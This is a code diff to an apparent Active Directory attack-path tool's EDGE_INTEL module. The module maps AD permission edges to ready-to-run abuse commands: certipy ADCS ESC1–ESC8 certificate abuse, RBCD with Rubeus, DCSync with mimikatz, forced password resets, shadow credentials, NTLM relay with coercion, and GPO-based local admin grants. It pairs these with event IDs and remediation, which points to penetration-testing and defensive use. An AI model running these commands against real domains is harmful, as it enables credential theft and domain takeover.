-        `# Or Targeted Kerberoasting:\ntargetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip <dc_ip> --request-user '${tgtClean}'`;
+      return `# Option A (stealthy): Shadow Credentials (PKINIT)\n` +
+        `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtClean}'\n` +
+        `# Option B: Targeted Kerberoasting\n` +
+        `targetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip <dc_ip> --request-user '${tgtClean}'`;
     },
     windowsAbuse: (ctx) => {
-      const { srcSam, tgtName, tgtKind } = ctx;
+      const { srcSam, tgtName, tgtKind, dom } = ctx;
       const tgtClean = stripDomain(tgtName);
       const ov = aclTargetOverride(ctx, true);
       if (ov) return ov;
-      if (tgtKind === "Group") return `Add-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'`;
-      if (tgtKind === "GPO") return `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`;
-      return `Whisker.exe add /target:${tgtClean}`;
+      if (tgtKind === "Group") {
+        return `# Add controlled account to target group\nAdd-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'\n# Cleanup: remove the added member\nRemove-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'`;
+      }
+      if (tgtKind === "GPO") return `# Push scheduled task via GPO\nSharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`;
+      if (tgtKind === "Computer") {
+        return `# Step 1: Create attacker computer (needs ms-DS-MachineAccountQuota > 0)\n` +
+          `New-MachineAccount -MachineAccount '<evilpc>' -Password (ConvertTo-SecureString '<evil_pass>' -AsPlainText -Force)\n` +
+          `# Step 2: Configure RBCD on the target\n` +
+          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
+          `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
+          `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${tgtClean} /ptt\n` +
+          `# Cleanup: clear the RBCD attribute\n` +
+          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear PrincipalsAllowedToDelegateToAccount`;
+      }
+      if (tgtKind === "Domain") {
+        return `# Grant DCSync on domain root\nAdd-DomainObjectAcl -TargetIdentity '${domainDN(dom)}' -PrincipalIdentity '${srcSam}' -Rights DCSync\nlsadump::dcsync /domain:${dom} /user:krbtgt\n# Cleanup: remove the added DCSync ACE\nRemove-DomainObjectAcl -TargetIdentity '${domainDN(dom)}' -PrincipalIdentity '${srcSam}' -Rights DCSync`;
+      }
+      return `# Write msDS-KeyCredentialLink to authenticate via PKINIT\nWhisker.exe add /target:${tgtClean}`;
     },
     opsec: "Triggers Event ID 5136 recording exact attribute writes (msDS-KeyCredentialLink, servicePrincipalName, or RBCD).",
     remediation: "Remove GenericWrite ACE from non-Tier-0 accounts and audit attribute write delegations.",
@@ -513,12 +652,14 @@ export const EDGE_INTEL = {
     mitre: "T1098 (Password Reset)",
     summary: "Permits resetting the target account password without knowing its existing password, granting immediate account takeover.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set password '${stripDomain(tgtName)}' 'TempP@ss2026!'\n` +
+      `# Force-reset the target account's password\n` +
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set password '${stripDomain(tgtName)}' '<new_pass>'\n` +
       `# Or with Impacket:\n` +
-      `impacket-changepasswd '${dom}/${stripDomain(tgtName)}@${dc}' -reset -altuser '${srcSam}' -altpass '<pass>' -newpass 'TempP@ss2026!'\n` +
-      `# Or via rpcclient:\nrpcclient -U '${dom}/${srcSam}%<pass>' ${dc} -c 'setuserinfo2 "${stripDomain(tgtName)}" 23 "TempP@ss2026!"'`,
+      `impacket-changepasswd '${dom}/${stripDomain(tgtName)}@${dc}' -reset -altuser '${srcSam}' -altpass '<pass>' -newpass '<new_pass>'\n` +
+      `# Or via rpcclient:\nrpcclient -U '${dom}/${srcSam}%<pass>' ${dc} -c 'setuserinfo2 "${stripDomain(tgtName)}" 23 "<new_pass>"'`,
     windowsAbuse: ({ tgtName }) =>
-      `Set-DomainUserPassword -Identity '${stripDomain(tgtName)}' -AccountPassword (ConvertTo-SecureString 'TempP@ss2026!' -AsPlainText -Force)`,
+      `# Force-reset the target account's password\n` +
+      `Set-DomainUserPassword -Identity '${stripDomain(tgtName)}' -AccountPassword (ConvertTo-SecureString '<new_pass>' -AsPlainText -Force)`,
     opsec: "Loud on active user accounts (invalidates current password & sessions). Triggers Event ID 4724 (Attempt to reset an account's password).",
     remediation: "Remove User-Force-Change-Password extended right from non-Tier-0 or non-helpdesk principals.",
     references: ["BloodHound CE Edge: ForceChangePassword"]
@@ -529,9 +670,15 @@ export const EDGE_INTEL = {
     mitre: "T1098 (Security Group Membership Manipulation)",
     summary: "Permits adding principals into the target security group, inheriting all group ACLs and Tier-0 memberships.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${stripDomain(tgtName)}' '${srcSam}'`,
+      `# Add controlled account to the target group\n` +
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add groupMember '${stripDomain(tgtName)}' '${srcSam}'\n` +
+      `# Cleanup: remove the added member\n` +
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove groupMember '${stripDomain(tgtName)}' '${srcSam}'`,
     windowsAbuse: ({ srcSam, tgtName }) =>
-      `Add-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'`,
+      `# Add controlled account to the target group\n` +
+      `Add-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'\n` +
+      `# Cleanup: remove the added member\n` +
+      `Remove-DomainGroupMember -Identity '${stripDomain(tgtName)}' -Members '${srcSam}'`,
     opsec: "Logs Event ID 4728 (Global), 4732 (Local), or 4756 (Universal) + Event ID 5136 on member attribute.",
     remediation: "Remove WriteProperty(member) ACE on privileged or nested Tier-0 groups.",
     references: ["BloodHound CE Edge: AddMember"]
@@ -658,11 +805,22 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Steal or Forge Authentication Certificates - ESC1)",
     summary: "Template sets EnrolleeSuppliesSubject, requires no manager approval, and permits low-privilege enrollment with Client Authentication EKU, allowing arbitrary SAN impersonation.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${stripDomain(tgtName)}' -upn 'administrator@${dom}'\n` +
-      `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`,
-    windowsAbuse: ({ tgtName, dom }) =>
-      `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(tgtName)} /altname:administrator@${dom}\nRubeus.exe asktgt /user:administrator /certificate:cert.pem /ptt`,
+    linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
+      const tpl = stripDomain(srcName);
+      const ca = stripDomain(tgtName);
+      return `# Needs Enroll right on '${tpl}'; mint an Administrator certificate at '${ca}'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}'\n` +
+        `# Authenticate with the issued certificate to obtain TGT & NT hash\n` +
+        `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
+    },
+    windowsAbuse: ({ srcName, tgtName, dom }) => {
+      const tpl = stripDomain(srcName);
+      const ca = stripDomain(tgtName);
+      return `# Request a certificate with an Administrator SAN from '${ca}'\n` +
+        `Certify.exe request /ca:<ca_fqdn>\\${ca} /template:${tpl} /altname:administrator@${dom}\n` +
+        `# Request a TGT using the issued certificate\n` +
+        `Rubeus.exe asktgt /user:administrator /certificate:cert.pem /ptt`;
+    },
     opsec: "Logs Event ID 4886 & 4887 on the Enterprise CA with explicit SAN, followed by Event ID 4768 PKINIT TGT.",
     remediation: "Disable CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT on template or enable CT_FLAG_PEND_ALL_REQUESTS (CA Manager Approval).",
     references: ["SpecterOps Certified Pre-Owned: ESC1", "MITRE ATT&CK T1649"]
@@ -672,11 +830,20 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Any Purpose / SubCA EKU Template - ESC2)",
     summary: "Template defines Any Purpose EKU (2.5.29.37.0) or no EKU without manager approval, allowing certificates valid for client auth or code signing / subordinate CA issuance.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${stripDomain(tgtName)}' -upn 'administrator@${dom}'\n` +
-      `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`,
-    windowsAbuse: ({ tgtName, dom }) =>
-      `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(tgtName)} /altname:administrator@${dom}`,
+    linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
+      const tpl = stripDomain(srcName);
+      const ca = stripDomain(tgtName);
+      return `# Needs Enroll right on '${tpl}'; mint an Administrator certificate at '${ca}'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}'\n` +
+        `# Authenticate with the issued certificate\n` +
+        `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
+    },
+    windowsAbuse: ({ srcName, tgtName, dom }) => {
+      const tpl = stripDomain(srcName);
+      const ca = stripDomain(tgtName);
+      return `# Request a certificate with an Administrator SAN from '${ca}'\n` +
+        `Certify.exe request /ca:<ca_fqdn>\\${ca} /template:${tpl} /altname:administrator@${dom}`;
+    },
     opsec: "Logs CA issuance Event IDs 4886 / 4887 for an Any Purpose template.",
     remediation: "Replace Any Purpose / empty EKU with explicit least-privilege EKUs and enable CA Manager Approval if broad enrollment exists.",
     references: ["SpecterOps Certified Pre-Owned: ESC2", "MITRE ATT&CK T1649"]
@@ -686,14 +853,24 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Certificate Request Agent EKU - ESC3)",
     summary: "Template grants Certificate Request Agent EKU (1.3.6.1.4.1.311.20.2.1), enabling an enrolled agent certificate to request User/Admin auth certificates on behalf of other principals.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) =>
-      `# Step 1: Request Enrollment Agent certificate\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${stripDomain(tgtName)}'\n` +
-      `# Step 2: Enroll on behalf of Administrator\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template User -on-behalf-of 'administrator' -pfx ${srcSam}.pfx\n` +
-      `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`,
-    windowsAbuse: ({ tgtName, dom }) =>
-      `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(tgtName)}\nCertify.exe request /ca:<ca_fqdn>\\<ca> /template:User /onbehalfon:${dom}\\administrator /enrollcert:agent.pfx`,
+    linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
+      const tpl = stripDomain(srcName);
+      const ca = stripDomain(tgtName);
+      return `# Step 1: Request Enrollment Agent certificate on '${tpl}' at '${ca}'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}'\n` +
+        `# Step 2: Enroll on behalf of Administrator\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template User -on-behalf-of 'administrator' -pfx <agent>.pfx\n` +
+        `# Step 3: Authenticate with the issued Administrator certificate\n` +
+        `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
+    },
+    windowsAbuse: ({ srcName, tgtName, dom }) => {
+      const tpl = stripDomain(srcName);
+      const ca = stripDomain(tgtName);
+      return `# Step 1: Request Enrollment Agent certificate on '${tpl}'\n` +
+        `Certify.exe request /ca:<ca_fqdn>\\${ca} /template:${tpl}\n` +
+        `# Step 2: Enroll on behalf of Administrator\n` +
+        `Certify.exe request /ca:<ca_fqdn>\\${ca} /template:User /onbehalfon:${dom}\\administrator /enrollcert:agent.pfx`;
+    },
     opsec: "Logs Certificate Request Agent issuance followed by On-Behalf-Of (OBO) enrollment in CA Event IDs 4886/4887.",
     remediation: "Restrict Certificate Request Agent templates to trusted enrollment servers or require CA Manager Approval + Issuance Requirements.",
     references: ["SpecterOps Certified Pre-Owned: ESC3", "MITRE ATT&CK T1649"]
@@ -703,12 +880,16 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1649 (Vulnerable Certificate Template ACL - ESC4)",
     summary: "Non-Tier-0 principal holds WriteDacl, WriteOwner, or WriteProperty over the certificate template and can temporarily alter flags into an ESC1 template.",
-    linuxAbuse: ({ srcSam, tgtName, dom }) => {
-      const tpl = stripDomain(tgtName);
-      return `# Step 1: Back up & convert template to ESC1\n` +
+    linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
+      const tpl = stripDomain(srcName);
+      const ca = stripDomain(tgtName);
+      return `# Step 1: Back up & convert '${tpl}' into ESC1\n` +
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-default-configuration\n` +
-        `# Step 2: Request Administrator cert & restore template\n` +
-        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tpl}' -upn 'administrator@${dom}'\n` +
+        `# Step 2: Request Administrator cert at '${ca}'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}'\n` +
+        `# Step 3: Authenticate with the issued certificate\n` +
+        `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n` +
+        `# Cleanup: restore original template configuration\n` +
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-configuration ${tpl}.json`;
     },
     windowsAbuse: () =>
@@ -737,9 +918,17 @@ export const EDGE_INTEL = {
     mitre: "T1649 (Dangerous CA Permissions - ESC7)",
     summary: "Principal holds ManageCA or ManageCertificates privileges on the Enterprise CA, enabling EDITF_ATTRIBUTESUBJECTALTNAME2 toggling, SubCA template enabling, or approving pending requests.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Step 1: Add yourself as a CA Officer\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -add-officer '${srcSam}'\n` +
+      `# Step 2: Enable SubCA template and request Administrator cert\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -enable-template SubCA\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${dom}'`,
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${dom}'\n` +
+      `# Step 3: Approve the pending request, retrieve the cert, and authenticate\n` +
+      `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -issue-request <request_id>\n` +
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -retrieve <request_id>\n` +
+      `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n` +
+      `# Cleanup: remove temporary CA officer\n` +
+      `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -remove-officer '${srcSam}'`,
     windowsAbuse: ({ tgtName }) =>
       `certutil -config <ca_fqdn>\\${stripDomain(tgtName)} -setreg policy\\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2`,
     opsec: "Triggers CA configuration change Event IDs 4890 / 4899 and high-risk officer role grants.",
@@ -767,8 +956,8 @@ export const EDGE_INTEL = {
     mitre: "T1557 / T1649 (NTLM Relay to ADCS Web Enrollment - ESC8)",
     summary: "CA HTTP Web Enrollment endpoint accepts NTLM authentication without Extended Protection for Authentication (EPA), permitting relayed Domain Controller coercion.",
     linuxAbuse: ({ tgtName, dc }) =>
-      `# Terminal 1: Start ADCS relay listener\n` +
-      `impacket-ntlmrelayx -t 'http://${stripDomain(tgtName)}/certsrv/certfnsh.asp' --adcs --template DomainController\n` +
+      `# Terminal 1: Start ADCS relay listener targeting CA '${stripDomain(tgtName)}' web enrollment\n` +
+      `impacket-ntlmrelayx -t 'http://<ca_host>/certsrv/certfnsh.asp' --adcs --template DomainController\n` +
       `# Terminal 2: Coerce Domain Controller authentication\n` +
       `nxc smb ${dc} -u '<user>' -p '<pass>' -M coerce_plus -o LISTENER=<attacker_ip>`,
     windowsAbuse: () =>
@@ -785,9 +974,9 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcName, tgtName, dom }) => {
       const tpl = stripDomain(srcName);
       return `# Step 1: Request certificate (check template MinKeySize if 4096 is required)\n` +
-        `certipy req -u 'user@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tpl}'\n` +
+        `certipy req -u '<user>@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${tpl}'\n` +
         `# Step 2: Obtain TGT carrying ${stripDomain(tgtName)} privileges\n` +
-        `certipy auth -pfx user.pfx -dc-ip <dc_ip>`;
+        `certipy auth -pfx <user>.pfx -dc-ip <dc_ip>`;
     },
     windowsAbuse: ({ srcName }) =>
       `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(srcName)}\nRubeus.exe asktgt /user:<user> /certificate:cert.pem /ptt`,
@@ -884,9 +1073,15 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1136.002 (Create Account: Domain Account)",
     summary: "Permits creating new child objects (such as computer accounts) under the target OU. It gives no control over objects already there, so attack paths do not follow it.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add computer 'PWNPC' 'Password123!' --ou '<DN of ${stripDomain(tgtName)}>'`,
+      `# Needs a free machine account (ms-DS-MachineAccountQuota > 0); create under OU\n` +
+      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' add computer '<new_pc>' '<new_pass>' --ou '<DN of ${stripDomain(tgtName)}>'\n` +
+      `# Cleanup: remove the created computer object\n` +
+      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' remove object 'CN=<new_pc>,<DN of ${stripDomain(tgtName)}>'`,
     windowsAbuse: ({ tgtName }) =>
-      `New-ADComputer -Name 'PWNPC' -Path '<DN of ${stripDomain(tgtName)}>'`,
+      `# Needs a free machine account (ms-DS-MachineAccountQuota > 0); create under OU\n` +
+      `New-ADComputer -Name '<new_pc>' -Path '<DN of ${stripDomain(tgtName)}>'\n` +
+      `# Cleanup: remove the created computer object\n` +
+      `Remove-ADComputer -Identity '<new_pc>' -Confirm:$false`,
     opsec: "Generates Event ID 4741 (computer account created) and Event ID 5137 (directory service object created).",
     remediation: "Restrict CreateChild rights on organizational units strictly to Tier-0 administrators.",
     references: ["MITRE ATT&CK T1136.002"]
@@ -1053,8 +1248,10 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ADCS Escalation",
     mitre: "T1649 (ADCS ICPR RPC Relay)",
     summary: "Enterprise CA ICPR RPC interface does not enforce IF_ENFORCEENCRYPTICERTREQUEST, enabling NTLM relay over MS-ICPR to enroll certificates on behalf of coerced hosts.",
-    linuxAbuse: ({ tgtName, dc }) =>
-      `certipy relay -target 'rpc://${dc}' -ca '${stripDomain(tgtName)}' -template DomainController\n` +
+    linuxAbuse: ({ tgtName }) =>
+      `# Start an RPC relay targeting CA '${stripDomain(tgtName)}'\n` +
+      `certipy relay -target 'rpc://<ca_host>' -ca '${stripDomain(tgtName)}' -template DomainController\n` +
+      `# Coerce a Domain Controller toward the relay\n` +
       `petitpotam.py -u '<user>' -p '<pass>' <attacker_ip> <target_dc>`,
     windowsAbuse: ({ tgtName }) =>
       `# Audit InterfaceFlags on CA:\ncertutil -config "${stripDomain(tgtName)}" -getreg CA\\InterfaceFlags`,
@@ -1189,7 +1386,7 @@ PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLow
       `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${srcSam}' msDS-AllowedToDelegateTo -v 'ldap/${dc}'\n` +
       `impacket-getST -spn 'ldap/${dc}' -impersonate Administrator '${dom}/${srcSam}'`,
     windowsAbuse: ({ srcSam, dc }) =>
-      `Set-ADComputer '${srcSam}' -Add @{'msDS-AllowedToDelegateTo'='ldap/${dc}'} # or RBCD: Set-ADComputer '${srcSam}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer 'EVILPC')`,
+      `Set-ADComputer '${srcSam}' -Add @{'msDS-AllowedToDelegateTo'='ldap/${dc}'} # or RBCD: Set-ADComputer '${srcSam}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')`,
     opsec: "Modifies computer UAC/delegation attributes (Event ID 4742 / 5136) followed by S4U2Self/S4U2Proxy TGS requests (Event ID 4769).",
     remediation: "Revoke WriteDacl/WriteOwner/GenericAll/GenericWrite on computer objects from non-Tier-0 principals.",
     references: ["BloodHound Constrained Delegation Abuse", "MITRE ATT&CK T1134"]
@@ -1223,9 +1420,13 @@ export function getEdgeIntel({
   } else if (srcKind === "Computer") {
     srcSam = computerSam(safeSrc);
     idNote = `# ${srcSam} is a computer account. Authenticate with its hash (-H <nt>) or AES key, not a password; swap -p '<pass>' for -H '<nt>' below.\n`;
+  } else if (srcKind === "GMSA") {
+    srcSam = computerSam(safeSrc);
+    idNote = `# ${srcSam} is a gMSA account. Authenticate with its NT hash (-H <nt> or -hashes :<nt>), not a password; swap -p '<pass>' for -H '<nt>' below.\n`;
   }
   if (!["User", "Group", "Computer", "GMSA"].includes(srcKind)) {
-    idNote = `# ${stripDomain(srcName)} is not an account, so nothing can log in as it. Where a command uses it as the user name, put an account of your own.\n`;
+    srcSam = "<user>";
+    idNote = `# ${stripDomain(srcName)} is not an account, so nothing can log in as it. Put an account of your own where you see <user>.\n`;
   }
   const ctx = { kind, srcName: markName(safeSrc), srcSam, srcKind, tgtName: markName(safeTgt), tgtKind, dom, dc };
   const renamed = safeSrc !== String(srcName || "") || safeTgt !== String(tgtName || "");
